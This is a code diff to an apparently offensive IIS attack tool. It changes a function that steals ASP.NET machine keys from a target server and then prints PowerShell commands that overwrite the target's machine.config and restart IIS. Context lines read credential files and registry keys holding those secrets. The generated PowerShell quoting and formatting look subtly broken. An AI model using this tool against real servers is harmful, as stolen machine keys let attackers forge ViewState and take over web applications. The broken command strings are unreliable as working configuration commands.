@@ -784,7 +784,9 @@ def cmd_eval(a):
 
 
 def cmd_steal_keys(a):
-    """窃取 .NET Machine Keys（machineKey + AutoGenKeys）——自动化"""
+    """窃取 .NET Machine Keys 并自动衔接生成新 key（窃取 → 生成 → 输出替换命令，一气呵成）"""
+    import secrets
+
     t = NemesIIS(a.target, a.verbose, a.timeout)
     if not t.check(a.arch):
         print("[-] 无可用载体")
@@ -829,6 +831,37 @@ def cmd_steal_keys(a):
         print("      C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config")
         print('      reg query "HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys" /s')
         return 1
+
+    # ===== 自动衔接：窃取成功后立即生成新 key + 输出替换命令 =====
+    print("")
+    print("=" * 60)
+    print("[*] 窃取成功，自动衔接生成新 Machine Keys ...")
+    print("=" * 60)
+
+    validation_key = secrets.token_hex(64)   # 128 字符
+    decryption_key = secrets.token_hex(32)   # 64 字符 (AES)
+
+    print("[+] 新 validationKey: %s" % validation_key)
+    print("[+] 新 decryptionKey: %s" % decryption_key)
+    print("")
+
+    print("[*] 请在目标服务器上以管理员身份执行以下替换命令：")
+    print("")
+    print("# 1. 更新 64位 machine.config")
+    print(r"powershell -Command `" + r"`" + r"& { $p='C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config'; $c=Get-Content $p -Raw; $c=$c -replace '<machineKey[^>]*/>', '<machineKey validationKey=\"%s\" decryptionKey=\"%s\" validation=\"SHA1\" decryption=\"AES\" />' -f '%s','%s'; $c | Set-Content $p }`" % (validation_key, decryption_key, validation_key, decryption_key))
+    print("")
+    print("# 2. 更新 32位 machine.config")
+    print(r"powershell -Command `" + r"`" + r"& { $p='C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config'; $c=Get-Content $p -Raw; $c=$c -replace '<machineKey[^>]*/>', '<machineKey validationKey=\"%s\" decryptionKey=\"%s\" validation=\"SHA1\" decryption=\"AES\" />' -f '%s','%s'; $c | Set-Content $p }`" % (validation_key, decryption_key, validation_key, decryption_key))
+    print("")
+    print("# 3. 重启 IIS")
+    print("iisreset")
+    print("")
+    print("# 4. 如应用程序有独立 web.config，也需更新其中的 machineKey")
+    print("")
+    print("⚠️  注意：IIS 应用池身份通常没有 HKLM 写权限")
+    print("    请在目标服务器上以 SYSTEM/Administrator 身份手动执行上述替换命令")
+    print("    打补丁 + 重启 IIS + rotate machine keys 三步缺一不可，否则攻击者凭旧 key")
+    print("    仍可伪造 ViewState 重新进入")
     return 0
 
 
